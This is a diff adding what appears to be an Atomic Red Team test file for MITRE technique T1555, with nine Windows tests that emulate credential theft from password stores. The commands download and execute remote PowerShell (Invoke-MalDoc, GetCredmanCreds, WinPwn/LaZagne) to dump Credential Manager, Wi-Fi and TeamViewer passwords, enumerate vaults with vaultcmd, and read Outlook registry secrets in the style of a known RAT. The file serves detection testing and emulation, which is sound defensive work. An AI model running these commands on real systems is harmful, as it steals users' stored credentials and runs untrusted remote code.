@@ -1,0 +1,98 @@
+technique_id: T1555
+name: Credentials from Password Stores
+platform: windows
+tests:
+- name: Extract Windows Credential Manager via VBA
+  description: 'This module will extract the credentials found within the Windows
+    credential manager and dump
+
+    them to $env:TEMP\windows-credentials.txt'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (iwr "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"
+    -UseBasicParsing)
+
+    Invoke-Maldoc -macroFile "PathToAtomicsFolder\T1555\src\T1555-macrocode.txt" -officeProduct
+    "Word" -sub "Extract"
+
+    '
+  cleanup: 'Remove-Item "$env:TEMP\windows-credentials.txt" -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Dump credentials from Windows Credential Manager With PowerShell [windows
+    Credentials]
+  description: This module will extract the credentials from Windows Credential Manager
+  command: "IEX (IWR 'https://raw.githubusercontent.com/TriggerMan-S/Windows-Credential-Manager/4ad208e70c80dd2a9961db40793da291b1981e01/GetCredmanCreds.ps1'\
+    \ -UseBasicParsing); Get-PasswordVaultCredentials -Force   \n"
+  cleanup: ''
+  input_arguments: {}
+- name: Dump credentials from Windows Credential Manager With PowerShell [web Credentials]
+  description: This module will extract the credentials from Windows Credential Manager
+  command: 'IEX (IWR ''https://raw.githubusercontent.com/TriggerMan-S/Windows-Credential-Manager/4ad208e70c80dd2a9961db40793da291b1981e01/GetCredmanCreds.ps1''
+    -UseBasicParsing); Get-CredManCreds -Force
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Windows
+    Credentials]
+  description: This module will enumerate credentials stored in Windows Credentials
+    vault of Windows Credential Manager using builtin utility vaultcmd.exe
+  command: 'vaultcmd /listcreds:"Windows Credentials" /all
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Web
+    Credentials]
+  description: This module will enumerate credentials stored in Web Credentials vault
+    of Windows Credential Manager using builtin utility vaultcmd.exe
+  command: 'vaultcmd /listcreds:"Web Credentials" /all
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - lazagne
+  description: "The [LaZagne project](https://github.com/AlessandroZ/LaZagne) is an\
+    \ open source application used to retrieve lots of passwords stored on a local\
+    \ computer. \nEach software stores its passwords using different techniques (plaintext,\
+    \ APIs, custom algorithms, databases, etc.). \nThis tool has been developed for\
+    \ the purpose of finding these passwords for the most commonly-used software"
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    lazagnemodule -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - Wifi Credentials
+  description: Loot local Credentials - Wifi Credentials technique via function of
+    WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    wificreds -consoleoutput -noninteractive  '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - Decrypt Teamviewer Passwords
+  description: Loot local Credentials - Decrypt Teamviewer Passwords technique via
+    function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    decryptteamviewer -consoleoutput -noninteractive  '
+  cleanup: ''
+  input_arguments: {}
+- name: Warzone/AveMaria RAT Style Credential Theft via Outlook Registry
+  description: Emulates behaviors seen in the Warzone/AveMaria RAT, where credentials
+    associated with a user's Microsoft Outlook profile are stolen through registry
+    access. (https://www.splunk.com/en_us/blog/security/defending-the-gates-understanding-and-detecting-ave-maria-warzone-rat.html)
+  command: "$hexId = \"9375CFF0413111d3B88A00104B2A6676\"\nGet-ChildItem \"HKCU:\\\
+    Software\\Microsoft\\Office\\*\\Profiles\\*\" -Recurse -Force -ErrorAction SilentlyContinue\
+    \ | Where-Object { $_.PSChildName -eq $hexId } | ForEach-Object{Get-ItemProperty\
+    \ -Path $_.FullName}\nif(Test-Path -Path \"HKCU:\\Software\\Microsoft\\Windows\
+    \ NT\\CurrentVersion\\Windows Messaging Subsystem\\Profiles\\Outlook\\$hexId\"\
+    ){\n  Get-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\\
+    Windows Messaging Subsystem\\Profiles\\Outlook\\$hexId\"\n}\nif(Test-Path -Path\
+    \ \"HKCU:\\Software\\Microsoft\\Windows Messaging Subsystem\\Profiles\\$hexId\"\
+    ){\n  Get-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows Messaging Subsystem\\\
+    Profiles\\$hexId\"\n}\n"
+  cleanup: ''
+  input_arguments: {}
